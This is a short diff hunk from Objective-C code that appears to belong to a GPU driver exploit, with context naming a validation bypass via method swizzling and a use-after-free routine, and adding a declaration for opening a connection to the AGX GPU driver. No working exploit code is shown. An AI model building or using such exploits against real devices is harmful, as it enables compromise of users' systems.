@@ -3651,6 +3651,8 @@ static void gpu_bypass_validation(void) {
     jpegUAFFlog(@"[+] validation bypass: swizzle + assertion handler + SIGABRT");
 }
 
+static io_connect_t gpu_open_agx(uint32_t *outType);
+
 NSString *ModGPUUAF(void) {
     NSMutableString *out = [NSMutableString string];
     [@"" writeToFile:jpegUAFFile() atomically:YES
